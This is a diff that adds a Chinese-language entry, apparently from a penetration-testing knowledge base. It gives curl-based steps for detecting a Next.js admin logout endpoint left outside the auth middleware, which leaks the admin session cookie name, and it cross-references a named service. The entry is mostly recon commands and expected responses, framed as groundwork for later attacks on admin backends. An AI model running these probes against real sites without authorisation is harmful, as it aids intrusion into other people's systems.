@@ -1,0 +1,113 @@
+# 后台 /api/admin/logout 落在鉴权中间件 matcher 精确路径之外
+
+## 适用场景 / 原理
+
+Next.js App Router（或同类路由级 middleware）把后台鉴权写成 matcher：
+
+```js
+matcher: ['/api/admin/:path*']
+```
+
+若又用**精确字符串**把登出端点从 matcher 中排除（常见于「登出不需要登录」的写法），该端点会整条漏出鉴权层。识别特征是：
+
+- 同前缀的正常端点回 401（前缀保护真实）；
+- 随机未注册子路径回 404（路由不存在，排除「整前缀都 401」的误判）；
+- 只有精确 `/api/admin/logout` 变成 405（GET 无 handler），零 Cookie POST 直接进业务处理。
+
+## 前置条件
+
+- 零账号 / 零 Cookie / 零 Authorization。
+- `curl -sk --noproxy '*'` 直连（走代理会改出口 IP，可能得到不同响应）。
+- 桌面浏览器 UA。
+
+## 步骤 0：前缀基线
+
+```bash
+H=https://<admin-host>
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+
+for p in products orders; do
+  curl -sk --noproxy '*' -A "$UA" -o /dev/null -w "$p %{http_code} %{size_download}\n" \
+    "$H/api/admin/$p"
+done
+# 期望：401 / 24B {"error":"UNAUTHORIZED"}
+
+curl -sk --noproxy '*' -A "$UA" -o /dev/null -w 'random %{http_code} %{size_download}\n' \
+  "$H/api/admin/zzq-random-9f3kq"
+# 期望：404 / 12667B 左右 Next.js 兜底 HTML
+```
+
+> 关键：本实现的随机路径是 **404 兜底**（不是 401 catch-all）。如果随机路径返回 401，说明该站是另一种 matcher 形态，判据要按「401 为前缀 catch-all」重建，可参照库内 id=27266 的写法。
+
+## 步骤 1：精确路径差分
+
+```bash
+curl -sk --noproxy '*' -A "$UA" -D - -o /dev/null "$H/api/admin/logout"
+# 期望：405 / 0B，且无 UNAUTHORIZED 体（重复 2 次稳定）
+
+curl -sk --noproxy '*' -o /dev/null -w '%{http_code}\n' "$H/api/admin/logout/zzq"   # 404
+curl -sk --noproxy '*' -o /dev/null -w '%{http_code}\n' "$H/api/admin/zzq/logout"   # 404
+```
+
+只有精确 `/api/admin/logout` 变 405，子路径/前后缀仍 404 → matcher 用**精确字符串**排除，不是路由缺失，也不是前缀通配。
+
+## 步骤 2：POST 主判据（零凭据触发）
+
+```bash
+curl -sk --noproxy '*' -A "$UA" -D - -X POST "$H/api/admin/logout" \
+  -H 'Content-Length: 0'
+```
+
+期望：
+
+```http
+HTTP/2 200
+content-length: 11
+set-cookie: getgpt_admin=; Path=/; Max-Age=0; HttpOnly; SameSite=strict
+
+{"ok":true}
+```
+
+不同站点的 Cookie 前缀不同（本例 `getgpt_admin`），以响应为准。
+
+## 步骤 3：对照（排除整站兜底与请求回显）
+
+```bash
+curl -sk --noproxy '*' -A "$UA" -D - -o /dev/null "$H/admin/products"   # 307 → /admin/login
+curl -sk --noproxy '*' -A "$UA" -D - -o /dev/null "$H/admin/orders"     # 307 → /admin/login
+curl -sk --noproxy '*' -A "$UA" -o /dev/null -w '%{http_code} %{size_download}\n' \
+  "$H/api/admin/me"                                                      # 404 兜底
+```
+
+`/admin/*` 走公网相对路径登录跳转（未泄露内部 baseURL），`/api/admin/*` 未注册端点走 404 兜底，说明 200/405 不是全站兜底。
+
+## 判据
+
+1. 前缀保护真实（正常端点 401 / 随机路径 404 可复现）；
+2. 精确 `/api/admin/logout` 是唯一例外（GET 405 或 POST 200，无鉴权体）；
+3. 零 Cookie POST 能触发登出处理并下发清 Cookie，泄露 Cookie 名与属性；
+4. 子路径/前后缀不继承该例外。
+
+四条同时成立即命中。
+
+## 影响边界
+
+- 泄露：后台会话 Cookie 名与安全属性（`HttpOnly` / `SameSite=strict` / `Path=/`）、登出入口。
+- **不构成**：登出他人（无 Cookie 时服务端只清空当前请求的空会话，属空操作）、开放重定向（本实现无 Location 跳转）、内部地址泄露（本实现不回显 localhost）。
+- 定级 low；仅为后续打后台提供 Cookie 名与端点位置，不要单独当后台突破路径。
+
+## 常见失败原因
+
+| 现象 | 原因 / 处理 |
+|---|---|
+| GET /api/admin/logout 也 401 | matcher 已修，或该站没有精确排除；本条不成立 |
+| 随机路径 401 而非 404 | 鉴权是前缀 catch-all；先重建 oracle，参照库内 id=27266 的判据 |
+| POST 303 且 Location 带 localhost | 另一种实现（泄露更多）；按 303 + Location 记录，勿套用本条「仅 Cookie 名」的结论 |
+| 所有路径都 200/404 同一 HTML | SPA/Next.js 兜底；必须用随机路径与真实端点做差分 |
+| 走代理 403 / 挑战页 | 改 `--noproxy '*'` 直连 |
+| 试图用它登出别人 | 无会话 Cookie 时是空操作，不是漏洞点 |
+
+## 关联条目
+
+- 同手法另一实例：库内 id=27266（PayPRM `admin.<主域>`）—— 该例随机路径 401、POST 303 且 `Location: https://localhost:3000/login?logout=1`，同时泄露内部 baseURL。
+- 本条是其变体：随机路径 **404**、POST **200**、仅泄露 Cookie 名与属性，无内部地址。复现时先判断是哪一种形态，再选判据。
